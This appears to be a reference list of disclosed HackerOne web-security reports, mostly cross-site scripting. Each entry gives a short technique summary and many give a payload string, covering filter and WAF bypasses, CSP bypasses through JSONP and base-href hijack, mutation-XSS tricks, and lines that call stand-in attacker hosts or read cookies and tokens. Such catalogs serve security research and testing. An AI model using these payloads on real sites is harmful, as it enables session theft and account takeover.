+- **H1 #1073725** — `document.write` iframe-`src` concat with fragment smuggling `&#'onload='alert(...)`.
+- **H1 #1073780** — ESI injection `<esi:vars>$(HTTP_HEADER{Cookie})</esi:vars>` dumps HttpOnly cookies.
+- **H1 #1082847** — `?config={...}` JSON client-config injection; unvalidated `Partial<{}>` props overwritten with `javascript:`.
+- **H1 #1083376** — hidden-input reflection + `accesskey=X onclick=alert(1)` low-interaction trigger.
+- **H1 #1084183** — unknown-tag sanitizer bypass in stored signature: `<xss onmouseover="alert(1)">`.
+- **H1 #1087061** — git `author_email` → `.html_safe` wiki `author_url` href with `onanimationstart` handler.
+- **H1 #1091118** — blind XSS `autofocus onfocus=eval(atob(this.id))` self-referencing base64, fires in livechat.
+- **H1 #1092678** — login-CSRF chain: self-XSS in username fires when CSRF forces victim into attacker's account.
+- **H1 #1100326** — sockjs `htmlfile` transport reflected XSS `/sock/1/0/0/0/htmlfile?c=alert('XSS')//`.
+- **H1 #1103258** — Mermaid `%%{init:...}%%` directive injection escaping into `<style>` innerHTML (stored).
+- **H1 #1110229** — search-engine snippet-rendering stored XSS (planted third-party HTML fires on DDG origin).
+- **H1 #111365** — `<form action>` attribute sink via open redirect to defeat query-string encoding.
+- **H1 #1132202** — toastr DOM sink via unescaped API `message`/`title`; `extraData` object-merge → admin ATO → RCE.
+- **H1 #1149144** — SSRF-render XSS: server fetches attacker URL, renders its path into response.
+- **H1 #115402** — widget/embed iframe delivery; multi-closer `"}');alert(1);console.log('` JS-context break.
+- **H1 #1166766** — CSP `frame-src` whitelisting attacker-registrable `*.firebaseapp.com` → iframe injection.
+- **H1 #1167034** — octal-escape alphabet-free JS bypass of uppercase-normalization WAFs.
+- **H1 #1184379** — RSS feed reader `<link rel="alternate" href="javascript:...">` fires on privileged localhost chrome.
+- **H1 #1187820** — accesskey `onclick` XSS on Revive-Adserver `statsBreakdown`; sibling-param partial-patch bypass.
+- **H1 #119022** — length-limit bypass: `<script>alert(1);//` split across 9-char DM group names.
+- **H1 #1196958** — clipboard DOM XSS: custom MIME `text/x-gfm-html` set on copy → pasted into `div.innerHTML`.
+- **H1 #1211148** — split-token attribute reconstruction via `document.write` template literal; pad input to force non-empty result set.
+- **H1 #1212067** — multipart `filename*=ASCII-8BIT''...%22...` quote/class bypass of upload sanitizer → `<a href>` breakout; `apis.google.com/complete/search?callback=setTimeout` JSONP CSP gadget.
+- **H1 #1212822** — Mermaid `"false"` type-confusion past `=== 'false'` sanitize check; CSP `'self'` bypass via same-origin pipeline artifact loaded in `iframe srcdoc`.
+- **H1 #123125** — nested-array parameter injection `properties[builder_id][onmouseover]` rendered as HTML attribute.
+- **H1 #1237321** — POST body echoed on any `.html` path; `enctype="text/plain"` CSRF with CRLF+`<script>` in input name.
+- **H1 #1238528** — Safari-only postMessage host-check bypass via non-empty `a.host` for `javascript:` scheme.
+- **H1 #124277** — React XSS via `?error[props][dangerouslySetInnerHTML][__html]` param pollution.
+- **H1 #1245165** — Relative Path Overwrite CSS exfil: `color_scheme=../` traversal → OAuth `state=` open redirect → same-origin CSS load.
+- **H1 #125027** — Angular CSTI detection `{{7*7}}` + sandbox escape via `constructor` chain.
+- **H1 #1251868** — WAF bypass via tag-removal reassembly: `o<br>nfocus` rejoin to `onfocus`.
+- **H1 #1003433** — comment-based attribute breakout `"<!--><Svg OnLoad=(confirm)(1)<!--` (trailing unclosed comment swallows tail).
+- **H1 #1040533** — `azertyuiop<<><img...>` leading-`<<>` prefix forces tag parse past `<` stripping.
+- **H1 #104559** — `f=xss#<body\t onload=confirm(String.fromCharCode(...))>` tab-as-space + fragment + fromCharCode.
+- **H1 #1058427** — `redirect_url` in POST JSON gifting API → `javascript:` on browser-open.
+- **H1 #106636** — `javascript:... //http://valid-url` multipart CSRF to cart `properties[Artwork file]`.
+- **H1 #116006** — Shopify cart `properties[builder_id]` JS-string breakout.
+- **H1 #1171403** — clickjacking chain for interaction-dependent reflected XSS via transparent iframe + identical background.
+- **H1 #118024** — markdown `[clickme](vbscript:...)` fires in IE compat mode; IE prompts user to enable compat mode (social-engineering nuance).
+- **H1 #1183336** — `</script><script>` breakout inside script string; tag-name obfuscation `scr\aaa`.
+- **H1 #119250** — CSS `expression()` via `padding=}%0a{}*{x:expression(alert(1))}%0a{`.
+- **H1 #1194254** — `return_to=javascript:alert(location)` executes in Safari only (not Chrome/Firefox).
+- **H1 #119471** — jQuery `$(n.getMainTweet().source).attr("href")` selector-to-node sink.
+- **H1 #1196989** — `href="j%0A%0Davascript:confirm(1)"` CRLF-in-scheme.
+- **H1 #1198517** — GitLab custom emoji `:name:` unescaped `src` → `onerror` stored XSS.
+- **H1 #1216203** — OAuth error-branch reflection: `redirect_to` into mobile error page `<a href>`.
+- **H1 #1218173** — Bootstrap <3.4.1/4.0.0–4.3.0 `data-template`/`data-content` XSS (CVE-2019-8331).
+- **H1 #1221942** — reflected XSS + missing X-Frame-Options → clickjacking PoC; `?s=`)</script><script>alert(document.cookie)</script>`.
+- **H1 #1223575** — Telerik `ReportViewer.axd?optype=Parameters&bgColor=` attribute injection.
+- **H1 #122849** — `javascript:...//https://cdn.shopify.com/...` stored in artwork URL-upload field.
+- **H1 #123278** — kramdown `{:target="_blank"}` → reverse tabnabbing (missing rel=noopener).
+- **H1 #1243650** — Cisco ASA CVE-2020-3580 POST-XSS: `POST /+CSCOE+/saml/sp/acs?tgname=a` + `SAMLResponse="><svg/onload=...>`.
+- **H1 #124429** — tamper `discount[applies_to_resource]=customer_saved_search` + `applies_to_id` to force render of stored XSS.
+- **H1 #1244722** — XSS in URL path segments, not just params: `/search/suggest/q/xss<img src=x onerror=alert()>1337`.
+- **H1 #1244731** — `OprId=11'><input onfocus=eval(atob('...')) autofocus>`.
+- **H1 #1245787** — stored `javascript:` in `url`/`thumbnail_url` of API-indexed documents.
+- **H1 #1250199** — blocked-literal bypass via `String.fromCharCode` in `url=` param.
+- **H1 #125059** — password-reset new-password field XSS fires via "show password" toggle.
+- **H1 #125112** — script-context breakout in `utm_campaign`: `ttttt');</script><script>alert(0)</script>`.
+- **H1 #125179** — `?icl_action=reminder_popup&target=javascript:alert(/test/);//` popup-trigger param combo.
+- **H1 #1252059** — null-byte attribute-name split `"><details%00open%00ontoggle=alert()>`.
+- **H1 #125498** — jQuery prettyPhoto hash-based DOM XSS: `#prettyPhoto[i]/x,<svg onload=...>/x`.
+- **H1 #1256777** — `<Base Href="//attacker.com">` base-href hijack under strict CSP on empty-repo/setup pages.
+- **H1 #126099** — induce plugin SQL format-string error (`events_per_page=$%`) → attacker-URL error banner persisted in WP admin Dashboard.
+- **H1 #126197** — `.tar.gz` first-256-byte `<html><script>` MIME-sniff XSS (IE).
+- **H1 #126539** — JS function-argument injection: `signup=confirm(document.domain)` lands as raw unquoted arg, no quote breakout needed.
+- **H1 #127163** — array-parameter encoding bypass: `?query[]=secalert"/><marquee onstart=alert(1)>` when scalar is encoded.
+- **H1 #127259** — `document.location.href=location.hash.slice(1)` sink fed by `#javascript:alert(...)`; null-byte tag evasion `<script/%00%00v%00%00>` (IE) via `action[][]` array param.
+- **H1 #1276742** — stored `data:image/svg+xml;base64,<svg onload=XHR to /admin>` in rich-text `<img src>` — opening image in new tab executes onload.
+- **H1 #127948** — WP Stream activity-log blind XSS via `Referer:`-forced redirect to `plugin-editor.php?file=<script>...`.
+- **H1 #1305477** / **#1315907** — Akamai "Open ARL" XSS: `/7/0/33/1d/<host>/<path>?where="><svg...>` ARL format reflects params via proxied origins.
+- **H1 #1317024** — Android exported Activity WebView extras (`smSPageURL`/`smSPageHTML`) → loadDataWithBaseURL JS → cookie theft.
+- **H1 #132104** — WebSocket frame tampering of Slack `{"type":"mm"}` undo/redo to set `url` = `javascript:` (link guard only on public-share path).
+- **H1 #1321358** — RDoc filename injection: `touch "\"><object src=1 onerror=alert(1);>x"` → unescaped filenames in generated index.
+- **H1 #134061** — Livefyre `?lf-content=attacker:collection_id:content_id` → client fetches attacker JSON, injects `bodyHtml` unsanitized.
+- **H1 #134546** — Flash SWF `jsinitfunctio%gn=` invalid-escape param-name bypass; backticks + Chrome auto `id="plugin"`.
+- **H1 #136333** — GitLab wiki serves committed `index.html` raw (no CSP) → stored XSS for API-token theft.
+- **H1 #1379400** — Rocket.Chat `sendMessage` system MessageTypes (`snippetId`/`role`/`transferredTo.name`) skip `escapeHTML` render paths.
+- **H1 #1397940** — XSSJacking: self-XSS in image-URL field + in-app iframe surface to defeat `X-Frame-Options: SAMEORIGIN`.
+- **H1 #1398305** — GitLab Banzai `data-sourcepos` unescaped interpolation; gl-emoji `data-name` entity-encoded attr feeding title/alt/src template string.
+- **H1 #1398706** — unregistered GCS bucket referenced by dashboard script/data loads → bucket-claim XSS.
+- **H1 #1404804** — js-xss `onIgnoreTag` conditional-comment (`<![endif]--`) parser-vs-browser differential smuggling onload attr.
+- **H1 #1420529** — JSFuck quote/char-set-less payload in `onsubmit` handler + clickjacking chain.
+- **H1 #142135** — `callback` as global function NAME (`parent.requestAnimationFrame(...)`) with dots-in-param sanitizer exploit; imagejs polyglot images.
+- **H1 #143240** — OAuth `redirect_uri` → attacker CORS JSON → unescaped `authorize_url` in `<form action='...'>` template injection.
+- **H1 #1436142** — CSP nonce placeholder substitution `<script nonce=%READER-TITLE-NONCE%>`; `%READER-CREDITS%` from `<meta name="author">` unescaped.
+- **H1 #1436558** — mobile-browser UXSS chain: page-controlled `nodeTag` into privileged mainframe JS; token theft via setAttribute/postMessage values.
+- **H1 #1438028** — Referer token leak (loading template lacks referrer meta) + `javascript:` session-restore → XSS on `internal://`.
+- **H1 #1444151** — Rails TagHelper attribute-NAME/tag-NAME injection via user-controlled `data:`/`aria:` hash keys or `tag()` tag names.
+- **H1 #1455987** — exported Android `SMFeedbackActivity` WebView extras → JS-enabled loadDataWithBaseURL cookie theft.
+- **H1 #146336** — `\u0026;`-smuggled extra param into script-loader URL (convertro) → injection into generated JS.
+- **H1 #1481207** — GitLab markdown `<pre data-sourcepos>` smuggle `<base href=https://attacker>` → relative nonce'd scripts load attacker JS (no base-uri).
+- **H1 #149279** — SQL-error-echo XSS: base64 `thequery=select <svg onload=alert(1)>` reflected in unencoded error.
+- **H1 #150083** — HTTP parameter pollution merging two same-param values into a `<script>` via JS comment (WAF defeat).
+- **H1 #150179** — IE 302-redirect raw-path `<>` delivery to 404 XSS; pad >512 bytes to defeat friendly-error threshold.
+- **H1 #151117** — full-viewport overlay stored XSS: 5000px `onmouseover` nickname forces trigger on load.
+- **H1 #151231** — ZIP magic-bytes + embedded HTML MIME-sniff stored XSS (IE).
+- **H1 #1518343** — `indexOf`-not-prefix URL check: `ionUrl=javascript:...//https://evernote.com/`; reach dead render branch via `view=after-save-note`.
+- **H1 #152013** — cookie-as-storage stored XSS: reflected cookie value carrying `data:` href anchor, delivered via hidden-iframe CSRF.
+- **H1 #152416** — regex img-parser bypass: `<img src="/foo onerror=alert(/xss/) // " />` mixed quotes break non-greedy src capture.
+- **H1 #1530898** — Rails `SafeListSanitizer` mXSS `<select><style><script>alert(1)</script></style></select>` (nokogiri-JRuby vs CRuby parse divergence).
+- **H1 #153618** — path traversal to same-origin JSONP: `?tags=../../comments_dal/.../getGlobalLoginSettings.json?callback=alert(1)//`.
+- **H1 #1542510** — user-configurable third-party API (ZenTao) response fields rendered into UI → `"url":"javascript:..."` + giant click-lure `"id":"<img height=10000 width=10000>"`.
+- **H1 #155228** — legacy `flashmediaelement.swf?jsinitfunctio%gn=alert\`1\`` malformed-param-name bypass (WP mediaelement <4.5.2).
+- **H1 #156347** — JSON object KEY as payload: attribute name `<img src=1 onerror=alert(1)>` rendered unescaped in dropdowns (keys unescaped, values escaped).
+- **H1 #1567186** — OAuth `response_mode=web_message`→`fragment` tamper → tokens in fragment; same-origin iframe reads `parent.location.href` via `window.name`, postMessages out.
+- **H1 #1579645** — Rails-UJS `data-disable-with` attribute (missed by DOMPurify) → HTML-on-disabled-link XSS; CSP-strict pivot to admin-escalation form.
+- **H1 #158749** — DOM `<base href>` injection via pathname: `//assessmentBase/` attacker-registrable → relative script hijack.
+- **H1 #1588732** — jQuery `$('<ul>').append(html)` executes `<script>` in deploy-key title, bypasses CSP `'strict-dynamic'`.
+- **H1 #1597271** — keyword-free accessor `onerror=top[8680439..toString(30)](1337+document.cookie)` (base-30 "alert").
+- **H1 #1598347** — dead S3 bucket in legacy widget script load → bucket registration → XSS on trusted origin.
+- **H1 #159878** — avatar-render JSON param (`pd2`/`jaw`) → 500 error page reflects payload with `Content-Type: text/html`.
+- **H1 #15125** — jQuery HTML-string builder `$("<div>...<img src='" + h + "'>...")` with `image_src` + `data:image/gif;base64,...'onload='alert(1000)` quote-breakout.
+- **H1 #153666** — JSONP CSP-bypass gadget `//analytics.twitter.com/tpm?tpm_cb=alert(document.domain)` combined with reflected XSS on another subdomain.
+- **H1 #154319** — 404 no-route path reflection via open redirect + double-encoded `%252e%252e`.
+- **H1 #156166** — DOM grep add: `"<a href="+document.URL+...` → innerHTML via fragment.
+- **H1 #157958** — `<title>` raw-text breakout on stored list name: `"></script></title><script>alert(1)</script>`.
+- **H1 #161621** — XSS via the HTTP method itself: garbage method `<img|src='3'|onerror=alert(3)/>` reflected in "Invalid HTTP method:" 405 error.
+- **H1 #1652046** — `<object type="text/x-scriptlet" data="...">` CSP bypass in applicant name fields, fires in admin review email.
+- **H1 #1665658** — GitHub-import API (`github_hostname`) smuggling → unsanitized imported label colors = stored XSS + CSP bypass.
+- **H1 #1668028** — Nextcloud Desktop sync notification renders upload filename as HTML (client-app sink).
+- **H1 #1669764** — autolink-breakout `https://example.com/"&gtsadf</a><img src=x onerror=...>`; exfil HttpOnly sessions via `fetch('/account/sessions/')` base64.
+- **H1 #168165** — plugin-gadget chain: `?s=' class=colorbox href=/attacker:9999>` makes colorbox plugin fetch+inject attacker HTML; bypass Cloudflare via origin hostname.
+- **H1 #168458** — omit JSONP `callback` on proxy endpoint → no Content-Type → browser sniffs JSON as HTML → stored product-title XSS.
+- **H1 #1687410** — OIDC discovery `authorization_endpoint` reflected into `<meta http-equiv=refresh>` → quote-breakout second http-equiv+svg.
+- **H1 #1694173** — SVG `<use href="data:image/svg+xml;base64,...">` nested `<image onerror>` past Rails sanitize (needs svg+use allowlisted).
+- **H1 #170369** — session-storage reflected XSS: payload stored on one URL, echoed in a `//<![CDATA[` JS block on a different page → `%22;alert(1)%2f%2f`.
+- **H1 #1707977** — Nextcloud Desktop (Qt) renders profile Full Name/Status Message as HTML in native dialog.
+- **H1 #1731349** — GitLab Kroki `pre[lang]` precedence bug → attr injection into generated `<img src>`; `data-diff-for-path` jQuery or Bootstrap popover CSP bypass.
+- **H1 #1758132** — autolink regex-unescaped quote: `http://#/\"style=...onmouseover=\"eval(String.fromCharCode(...))` extra attrs, fired via postMessage.
+- **H1 #1760213** — server-strips-quotes-after-WAF: `</sc"ript><sv"g/onloa"d=aler"t"(document.doma"in)>` reassembles into valid XSS after `"` removal → stored ATO.
+- **H1 #179695** — wp_unique_filename returns `0` on leading Unicode → file saved as `-1` and served/rendered as HTML.
+- **H1 #1805873** — PHP Symfony SVG `<use href="data:...">` base64 nested SVG `<image onerror>` bypass.
+- **H1 #18691** — Phabricator remarkup meme-macro nested parsing: `{meme, src= http://dummy//onerror=eval(prompt(1))// }`.
+- **H1 #1887917** — federated-embed trust: attacker Mastodon server JSON `url=javascript:...` → IRCCloud builds `<iframe src>`.
+- **H1 #1893186** — Nextcloud `richdocumentscode/proxy.php` same-origin plain-PHP proxy renders attacker HTML with NO CSP (full bypass).
+- **H1 #189378** — field blocks all tags EXCEPT `<html>` → `</title></head><html onmouseover=alert(2)>` fires on thank_you page.
+- **H1 #200355** — base64-encoded JSON config param decoded server-side → `after_widget` HTML field fires (invisible in URL).
+- **H1 #200753** — `?#&user=<h1>...` fragment delivery: script parses location.href, `?` in hash feeds params into innerHTML concat.
+- **H1 #2010530** — cookie parser splits on SPACES → `canary=asdf%20guvo=...` smuggles second cookie; `; Max-Age=99999999` persistent keylogger.
+- **H1 #203515** — plupload "file exceeds maximum upload size" error interpolates file.name → XSS in wp-admin BEFORE type validation.
+- **H1 #203912** — stored XSS fires only on admin "Send as Email" — email-generation/preview render path is a distinct sink.
+- **H1 #2058556** — dangling-markup mutation: `<a href=attacker...></a><base target="` unclosed swallows DOM → one-time execution.
+- **H1 #207042** — Marketo XDFrame postMessage → `$.ajax(message.mktoRequest.ajaxParams)` no origin check → attacker JSONP; reach iframe via `window['frames'][0]`.
+- **H1 #209736** — DOM remote-script sink: `pr_zip_location` param concatenated into `contents.js` script src → arbitrary JS load.
+- **H1 #21150** — `swfupload.swf?movieName="]);}catch(e){}if(!self.a)self.a=!alert(document.domain);//` flashvar+ActionScript try/catch close.
+- **H1 #2168002** — phpBB acp_icons emoji-pack import unescaped SMILEY_IMG → stored XSS every page; `pak=/proc/self/fd/<n>` race import.
+- **H1 #216822** — trusted-storage-origin chain: transloadit upload → app-trusted S3 → loaded via site's own imageproxy → stored XSS.
+- **H1 #217745** — `window.open("javascript:...")` opener XSS: about:blank window shares document.domain → `window.opener.eval('alert(1)')` in admin context.
+- **H1 #159984** — meta-tag attribute injection from profile bio: `0;url=http://bing.com" http-equiv="refresh`.
+- **H1 #1631447** — hidden boolean toggle `?edit=true` reveals unauthenticated markdown editor → stored XSS on login page.
+- **H1 #166699** — single-quote breakout into `data-url=` of `<script type='text/x-handlebars-template'>` block.
+- **H1 #166709** — JSON-cookie → autocomplete → DOM: tamper location cookie city → suggestion name renders unsanitized.
+- **H1 #1681208** — ServiceNow `logout_redirect.do?sysparm_url=//j%5c%5cjavascript%3aalert(document.domain)` backslash-obfuscated scheme bypass (CVE-2022-38463).
+- **H1 #1693150** — GitHub scoped-label `name::label` (`::` scope) + arbitrary color via import → issue/MR pages.
+- **H1 #1699762** — `www.shopify.com/markets?utm_source=" style="animation-name:swoop-up" onanimationstart="alert(1)` with real applied keyframe.
+- **H1 #1711847** — Nextcloud Desktop group-conversation name / Talk messages rendered as HTML in call dialog.
+- **H1 #171398** — SSO-SAML delivery for login-CSRF→self-XSS chain: extra-dot SAML email domain routes victim login to attacker SSO.
+- **H1 #172574** — Referer→stored→jQuery `.html()` string concat into WordPress follow form.
+- **H1 #172843** — Rockstar `comments_dal/getGlobalLoginSettings.json?callback=` path-traversal-to-JSONP (dup of #153618).
+- **H1 #1736317** — CSTI blacklist bypass `{{window['eval'](window['atob'](window['decodeURIComponent']('B64')))}}`.
+- **H1 #177508** — textarea-breakout + CSRF-to-global: `wishlistComment=</textarea><img src=x onerror=alert(1)>` token-less POST + entity-encoded form.
+- **H1 #179426** — URL-path HTML injection under strict CSP (`<h1>`/`<marquee>` non-JS impact detection).
+- **H1 #1818163** — JS-context breakout into tracking-function object literal: `" , internalSearchTerm: [7].map(alert) , numOfSearchResultsReturned: "b`.
+- **H1 #182160** — legacy `video-js.swf?readyFunction=alert(1)` — CSP `object-src` blocks Chrome but NOT IE11.
+- **H1 #1850235** — accesskey+onclick ColdFusion `fld_displaytype` + WAF-scope gap on alt-hostname.
+- **H1 #1853061** — `/render/<url>` SSRF-render endpoint wraps attacker HTML AND sets `<base href=attacker>`.
+- **H1 #186554** — attribute-only injection (no `<`) bypasses `"<.` tag-block: `z" onmouseover=... style="position:fixed;width:9999px;height:9999px"` full-viewport.
+- **H1 #1880896** — CSP-blocked XSS downgraded to `<meta http-equiv="refresh">` open redirect/UI redressing; audit `connect-src` localhost leaks.
+- **H1 #188185** — jQuery hash DOM XSS via attribute-selector injection: `#a.remote[href$=<img onerror=.../>`.
+- **H1 #1882592** — logout `?home=javascript:(alert('XSS'))()` on "return to your application" link.
+- **H1 #1882751** — CRLF-inside-attribute WAF bypass: `<HTMl%0Aonmouseover%0A=%0Aalert('XSS')%0Dx//`.
+- **H1 #188972** — dead Elastic Beanstalk subdomain script-load hijack (variant of dead S3/GCS claim).
+- **H1 #200034** — `localStorage.setItem` sink: `q="-alert(document.domain)-"` POST-only (GET 302-strips).
+- **H1 #200693** — RDoc case-mixed scheme bypass: `XSS[JaVaScriPt:alert(1)]`.
+- **H1 #2012636** — poll-answer full-viewport overlay variant: `style="position:fixed;border:999em solid green" onmouseover="alert(document.cookie)"`.
+- **H1 #202354** — rename file to `.html` + EXIF payload → nodeBB upload API serves as HTML (wrong auto-mime).
+- **H1 #205497** — reStructuredText anonymous hyperlink: `` `text`__. __ javascript:alert(1) ``.
+- **H1 #205498** — Textile markup: `"Security test link":javascript:alert(document.domain)`.
+- **H1 #208622** — style-attr expression() breakout: `p=airFiber);xss:expression(alert(1));border-image:url(foobar` (IE-only).
+- **H1 #212721** — `javascript://alert(document.domain);%2f%2f@` fake-authority scheme bypass.
+- **H1 #213190** — URL-prefix-validated param breakout: `siteBaseUrl=http://googl.com/%0a<body onload=%61lert(%64ocument.%63ookie)>`.
+- **H1 #214044** — cookie→admin-stored XSS: `_landing_page=javascript:alert(1)` before checkout → admin "first page visited" link renders it.
+- **H1 #217790** — Shopify Embedded App SDK twine: `Modal.input` emits `data-define` attr unescaped → `new Function("return ...") with($context)` eval; `'-alert(document.domain)-'`.
+- **H1 #218226** — WAF `on*`/`<script>` blacklist bypass via `<test/onbeforescriptexecute=confirm\`h1poc\`>` (Firefox) + 11 WAF-missed events (`onsearch`, `onwebkitanimationiteration`, `ondataavailable`, `onreceived`, `onpopstate`, `ontransitionend`).
+- **H1 #218872** — GitLab `.gitmodules` `url = javascript:alert('XSS');` → submodule dir click renders JS as link (stored).
+- **H1 #219170** — `<video><source onerror="javascript:alert(1)">` reflected in `;` path segment.
+- **H1 #219957** — Rocket.Chat `chat.postMessage` attachments `fields[0][value]` renders HTML only when `image_url` set and `<` leading (distinct render path).
+- **H1 #220494** — Algolia Awesome Autocomplete browser-extension innerHTML sink on GitHub search terms/repo names.
+- **H1 #220903** — WP theme-editor `/* Template Name: <script>confirm(document.cookie);</script> */` file-header comment → unescaped in admin editor list.
+- **H1 #2211561** — Nextcloud Text ctrl-shift-v "paste plaintext" writes into DOM innerHTML before schema filtering (HTML injection).
+- **H1 #221893** — Angular 1 sandbox-escape via `$evalAsync` + astNode UnaryExpression operator override; detect via `ng-bindable` attr.
+- **H1 #222040** — multi-context closer polyglot `1<!--'/*"/\*/...--></Script><Image Srcset=K */; Onerror=confirm\`1\` //>#` (srcset + `*/` close).
+- **H1 #2221104** — Keycloak reflected XSS via POST JSON object KEY `{"<img onerror=confirm('x') src/>":1}` echoed (JSON-key technique cross-vendor).
+- **H1 #222224** — stored Angular CSTI in First/Last Name: symbols restricted at registration but not on edit; `{{...$location.path...}}` variant.
+- **H1 #223331** — Weblate stored `javascript:confirm(document.domain)` in Editor Link preference → fires on Source-String click.
+- **H1 #223692** — Weblate Editor Link self-XSS `javaScript:alert(document.cookie);//confirm(1);` case-mixed scheme.
+- **H1 #2257080** — GitLab Banzai mXSS: HTML4(Nokogiri)-vs-HTML5 parser diff `<svg><style><img/src="0"onerror="alert(0)"></style></svg>`; link_pattern gsub double-replacement; Gollum `[[a|url]]` href source.
+- **H1 #226203** — stored XSS fires only in IE11 because CSP unsupported there (browser-CSP-support nuance).
+- **H1 #226428** — Shopify `?theme_handle=xx'-alert(document.cookie)-'` single-quote JS-string breakout in theme preview.
+- **H1 #227486** — canonical `<link>` attr injection + WAF stack: `%u0022` (blocks `%22`), `==` prefix, `confirm(/-/g`, `this.ownerDocument.domain`; `id="checkoutButton" onclick=` chained to existing `$("#checkout").trigger('click')` gadget.
+- **H1 #227809** — `image_url=data:text/html;base64,<script>` reflected → fires on "open image in new window" click.
+- **H1 #229735** — Weblate Editor Link format-string: name branch `javascript` so `%(branch)s:alert(1);//https://` becomes the javascript: scheme.
+- **H1 #230029** — PHP `strip_tags()` keeps attributes → `" onfocus="alert(1)" autofocus="true"` zero-interaction attribute-injection.
+- **H1 #230119** — Zomato mobile `category="--></script><svg/onload=';alert(document.domain);'>` script-context breakout (mobile-only page).
+- **H1 #230232** — `{{1+1}}→2`/`{{1==1}}→true` CSTI detection in checkout billing/shipping fields (Angular, not Jinja).
+- **H1 #2303609** — Rails Action-Controller `t()`: `_html`-suffixed missing-key I18n error is html_safe and echoes the key; unescaped `:default` (CVE-2020-15169, Action View only).
+- **H1 #231053** — postMessage (no origin check) + hasOwnProperty escaping bypass via `new File([""],"<img src=xx: onerror=alert(document.domain)>")` read-only `.name` not own property → innerHTML.
+- **H1 #3166579** — ASP.NET `Control.ResolveUrl` `~/` path reflection + `onload=print\`\`` backtick WAF dodge (also 3166581/82/85/87).
+- **H1 #317125** — server-side bracket-template `[[ const n='${name}' ]]`; `\x3cscript\x3e` hex escapes pass `<>` filter, decoded by JS lexer.
+- **H1 #3269780** — `OnFocus=;1^(print)\`\`^1` XOR+backtick call-expression WAF bypass + AutoFocus.
+- **H1 #330008** — path-concat open redirect accepts `javascript:` via `sign-inhttps://host/javascript:alert(1)/` prefix-pass.
+- **H1 #331110** — npm static dir-list filename XSS `"><iframe src="malware_frame.html">` (also #341044/#355458/#358641/#398285).
+- **H1 #341908** — DM-compose `text` param HTML injection polyglot `%3C%3C/%3Cx%3E/script/test000%3E%3C%3C/%3Cx%3Esvg onload=alert()%3E...` (HTML injection when CSP blocks JS).
+- **H1 #3443563** — CSS-escape string-token breakout `content:"\0026quot;; background:url(//attacker)"`.
+- **H1 #351275** — hash-param `$.getScript(urlParams.indicatorsFile)` remote-script sink `tv-chart.html#indicatorsFile=//attacker/...`.
+- **H1 #356809** — XLSX cell `<script>` renders into HTML `<td>` (exceljs parse-preview sink).
+- **H1 #3590583** — unquoted `url()` paren-breakout `data:image/png,x);background:url(//attacker/track)`.
+- **H1 #3590586** — CSS `position: fixed !important` defeats `strcasecmp($value,'fixed')===0`.
+- **H1 #3594137** — cookie tossing `Domain=.target.local; Path=/index.php/xss` seeds compose-session key → Roundcube ATO via attachment HTML (no CSP).
+- **H1 #3608199** — filename `<button formaction=.../email_addresses formmethod=post name=email value=attacker@example.com>Take over.zip</button>` → email-change ATO on click.
+- **H1 #374919** — postMessage handler validates `e.source===window.opener` (not origin) — attacker popup becomes opener (Drift).
+- **H1 #3779690** — GDPR "Download My Data" HTML export writes msg+username raw, fires in file:// context.
+- **H1 #378864** — extension `webtorrent.html#file:///etc/passwd` + `a[download] href=location.hash.slice(1)` local-file download.
+- **H1 #380045** — MITM body-field relocation keeping byte-length identical → content-hash integrity check still passes.
+- **H1 #402753** — WP `register_post_type` contributor-gap → arbitrary `post_meta` reflected by shortcode → stored XSS → admin privesc.
+- **H1 #406289** — WP broken-theme page reflects theme FOLDER name unescaped.
+- **H1 #409986** — Apache 400 page echoes raw body via malformed chunked+CL → `<script>` in error response.
+- **H1 #4114** — whitespace-inside-scheme `javascript\n:alert('xss')` beats contiguous scheme check.
+- **H1 #422043** — Shopify `Shopify.API.setWindowLocation` accepts `javascript:`; RFC-6265 longer-path cookie priority for stuffing.
+- **H1 #423218** — trust-any-tenant postMessage → `createMapAndMarkers` title HTML on shared checkout origin.
+- **H1 #425200** — `javascripT:paypal.com` allowlist pass + UPPERCASE `PAYPAL.com` global + `\x28` hex dodge.
+- **H1 #429298** — `htthttpps` substring-removal reassembly; `$.ajax` auto-eval of application/javascript via `REPORT_URL`.
+- **H1 #429873** — Rails Active Storage `.mml` `application/mathml+xml` inline + `<math href="javascript:">` Firefox (HTML5sec #130).
+- **H1 #435144** — chained `?q=` → `innerHTML=location.hash` sink; payload rides in fragment.
+- **H1 #44512** — moogaloop.swf `cdn_url` Flash SharedObject poisoning → persistent attacker SWF on player embeds.
+- **H1 #450315** — "reflected" error-dialog XSS actually STORED (unsanitized ID persists server-side).
+- **H1 #463915** — AV URL-Advisor first-party balloon + postMessage no-origin-check + clickjacking → universal XSS on any origin.
+- **H1 #472543** — IE<10 MIME-sniffs `text/plain` reflection as HTML (cure53) — check Content-Type before ruling out.
+- **H1 #496973** — branch-name stored XSS via git client (UI blocks, git doesn't) → MR-review notification email (GitLab).
+- **H1 #497724** — `esc_url()` bypass via legacy `javascript%u003A` (Microsoft %u encoding converted to `&#58;` after sanitize).
+- **H1 #499030** — Marketo postMessage `indexOf(event.origin)===0` prefix check bypassed by registering `app-sj17.ma` (different TLD, same label).
+- **H1 #500436** — `?extcss=//attacker/x.css` → `document.createElement('link')` href=param, no origin check (remote CSS).
+- **H1 #508184** — GitLab project-import cache-field trust bypass: `note_html=<img onerror>` + `cached_markdown_version=917504` (CACHE_COMMONMARK_VERSION) voiding invalidation.
+- **H1 #509930** — `wp_targeted_link_rel()` attribute-position regex quote-injection → `<a title=" target='abc' rel= onmouseover=... ">` (BuddyPress).
+- **H1 #526325** — GitLab Wiki hierarchical-link scheme injection: slug=javascript + `[XSS](.alert(1);)` prefix expansion; `JavaScript::SubClassName.function` truncates to scheme.
+- **H1 #531042** — complementary-param gating: payload only fires when sibling params (`xtl_coupon_code`/`xtl_amount`) also populated.
+- **H1 #534450** — gnar.grammarly.com `/cookies?name=X&value=Y` setter/echo + `noscript`-only img reflection → HttpOnly cookie read.
+- **H1 #56779** — SEO store-grader reflects attacker `<img src>` attrs unescaped (scraped-content reflection).
+- **H1 #605915** — dynamic SVG template breakout `color=f00"/><g onload=...>`; CSP blocks JS but missing `form-action` → phishing form.
+- **H1 #631956** — Steam Panorama `<Label html="true">` raw HTML; `SteamOverlayAPI.OpenExternalBrowserURL("file://.../calc.exe")` via SourceMod → RCE.
+- **H1 #632017** — stored-XSS OAuth harvest: FB SDK `FB.login` steals accessToken+signedRequest; login-CSRF+logout-CSRF chain.
+- **H1 #633231** — WP `stripcslashes()` in `shortcode_parse_atts()` turns `\x3a`→`:` after `esc_url()` → admin re-save activates.
